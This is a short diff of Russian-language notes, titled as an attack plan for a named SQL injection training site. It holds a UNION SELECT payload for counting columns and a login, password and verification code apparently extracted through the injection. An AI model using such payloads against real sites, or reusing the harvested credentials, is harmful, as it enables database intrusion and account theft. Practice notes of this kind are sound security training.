@@ -1,3 +1,5 @@
+План атаки учебного сайта http://injections.freakazo1d.ru
+
 	# количество столбцов
 ' UNION SELECT 1,2,3,4,5#
 названия столбцов
@@ -49,4 +51,5 @@ login -- OvLsemyonkinFmh
 password -- 24SiVq126kIu
 verification -- 2748
 accounts -- 962299!
+
 
